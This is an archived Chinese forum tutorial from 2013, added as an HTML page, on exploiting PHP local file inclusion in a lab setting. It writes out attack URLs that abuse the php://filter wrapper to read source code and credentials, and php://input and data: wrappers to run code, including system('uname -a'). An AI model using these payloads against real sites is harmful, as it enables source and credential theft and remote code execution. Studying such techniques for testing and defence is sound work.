@@ -1,0 +1,189 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>php LFI读php文件源码以及直接post webshell</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>php LFI读php文件源码以及直接post webshell</h1>
+
+<div class="meta">
+
+作者：妖妖灵
+
+<br>
+
+发布时间：2013-10-23 10:04:41
+
+<br>
+
+浏览：6063
+
+&nbsp;&nbsp;
+
+评论：18
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">php LFI读php文件源码以及直接post webshell</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2013-10-23 10:04:41</span>
+<span class="meta_comments"><a href="articles-24627.html#comments">18</a></span>
+                        <span class="meta_author"><a href="members-profile-5857.html" title="妖妖灵" rel="author" class="article-meta-data"><i class="fa fa-user"></i>妖妖灵</a></span>
+                        <span class="meta_eyes">6063</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+感谢 <a href="https://www.t00ls.com/space-uid-5960.html" target="_blank"><span style="color:#ED7E13">@w1ngs</span></a> 把内容贴出来，劳动成果是他的。<br>
+<br>
+<br>
+<br>
+最近在忙defcon的题目集训 其中有一套题目里 有个老外写的writeup中提到了LFI的另一种小技巧 <br>
+<br>
+原文请参考 <a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fddxhunter.wordpress.com%2F2010%2F03%2F10%2Flfis-exploitation-techniques%2F" target="_blank">http://ddxhunter.wordpress.com/2010/03/10/lfis-exploitation-techniques/</a><br>
+<br>
+PS: 该技巧并不是新的技术 神牛肯定已经用得觉得无聊了 所以当路过就行了 =_,=~ <br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp; 我等小菜仅仅当做自己知识的补充~ （默默蹲墙角ing~）<br>
+<br>
+<br>
+假设如下一个场景<div id="code0"><pre><code>(1) http://vulnerable/fileincl/example1.php?page=intro.php（该php文件包含LFI漏洞)&nbsp;&nbsp;<br>
+(2) 但是你没有地方可以upload你的webshell代码&nbsp; &nbsp;<br>
+(3) LFI只能读取到非php文件的源码（因为无法解析执行 只能被爆菊花）&nbsp;&nbsp;<br>
+(4) 如果你能读取到config.php之类文件 或许可以直接拿到数据库账号远程入侵进去&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;<br>
+&nbsp;&nbsp;<br>
+【现在的问题是】 LFI如何读取到php文件的源码?</code></pre></div>于是给大家做个演示 如果我正常用LFI去读/sqli/db.php文件 是无法读取它的源码 它会被当做php文件被执行<div id="code1"><pre><code>http://vulnerable/fileincl/example1.php?page=../sqli/db.php</code></pre></div><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1310/1310231223d419344fce4775b2.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1310/1310231223d419344fce4775b2.jpg" class="size-full visible animated" width="480px"></a></div><br>
+但是如果我用老外文章里说提到的方法 就能把指定php文件的源码以base64方式编码并被显示出来<div id="code2"><pre><code>http://vulnerable/fileincl/example1.php?page=php://filter/read=convert.base64-encode/resource=../sqli/db.php</code></pre></div><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1310/1310231223ddd6f823ed37a057.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1310/1310231223ddd6f823ed37a057.jpg" class="size-full visible animated" width="480px"></a></div><br>
+/sqli/db.php源码base64编码后的内容显示如下<div id="code3"><pre><code>PD9waHAgCiAgJGxuayA9IG15c3FsX2Nvbm5lY3QoImxvY2FsaG9zdCIsICJwZW50ZXN0ZXJsYWIiLCAicGVudGVzdGVybGFiIik7CiAgJGRiID0gbXlzcWxfc2VsZWN0X2RiKCdleGVyY2lzZXMnLCAkbG5rKTsKPz4K</code></pre></div>然后我们再去进行base64解码 解码后/sqli/db.php文件的源码一览无遗<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1310/13102312236176b9ed4e8cd81a.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1310/13102312236176b9ed4e8cd81a.jpg" class="size-full visible animated" width="480px"></a></div><br>
+看上去好像很厉害的样子...... 但是 =_,=||~ 再继续看下文~<br>
+<br>
+<br>
+******************* 我是邪恶的分割线 *******************<br>
+<br>
+<br>
+被 @扣子牛 bs了一番 又学到新的小技巧<br>
+<br>
+【技巧】php://input 和 data:<br>
+<br>
+php://input 详情可以参考<br>
+<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fzerofreak.blogspot.jp%2F2012%2F04%2Flfi-exploitation-via-phpinput-shelling.html" target="_blank">http://zerofreak.blogspot.jp/2012/04/lfi-exploitation-via-phpinput-shelling.html</a><br>
+<br>
+【条件】在allow_url_include = On 且 PHP &gt;= 5.2.0<br>
+<br>
+【优势】直接POST php代码并执行 <br>
+<br>
+【鸡肋】在allow_url_include = On 传说中就可以直接RFI了 不过没有vps的童鞋可以这样玩比较方便<br>
+<br>
+<br>
+在上面提到的同一个LFI漏洞点 我们又要来爆它一次菊花<div id="code4"><pre><code>http://vulnerable/fileincl/example1.php?page=intro.php</code></pre></div>访问如下URL并用burp直接修改HTTP包 追加php命令代码<div id="code5"><pre><code>http://vulnerable/fileincl/example1.php?page=php://input</code></pre></div><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1310/13102312249d4d044b95777e11.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1310/13102312249d4d044b95777e11.jpg" class="size-full visible animated" width="480px"></a></div><br>
+然后某君再一次被爆菊 &gt;_&lt;!~ (对不起~)<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1310/13102312247f67033ec3106935.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1310/13102312247f67033ec3106935.jpg" class="size-full visible animated" width="480px"></a></div><br>
+再换几种姿势继续&nbsp;&nbsp;data: 的方式<div id="code6"><pre><code>http://vulnerable/fileincl/example1.php?page=data://text/plain;base64,PD9waHBpbmZvKCk7Lyo=&nbsp; &nbsp;<br>
+http://vulnerable/fileincl/example1.php?page=data:;base64,PD9waHBpbmZvKCk7Lyo=&nbsp;&nbsp;<br>
+http://vulnerable/fileincl/example1.php?page=data:text/plain,&lt;?php system("uname -a");?&gt;</code></pre></div><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1310/131023122493e4fb66f77fa3d6.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1310/131023122493e4fb66f77fa3d6.jpg" class="size-full visible animated" width="480px"></a></div><br>
+剩下的大家再继续YY吧~<br>
+<br>
+由于时间关系 我也木有时间去深入了解其原理 <br>
+<br>
+为了Hacker精神建议大家去深入研究下 &gt;_&lt;!~</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/58/57_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-5857.html"><span>妖妖灵</span></a><span class="posts">106篇文章</span><span class="posts">1890篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
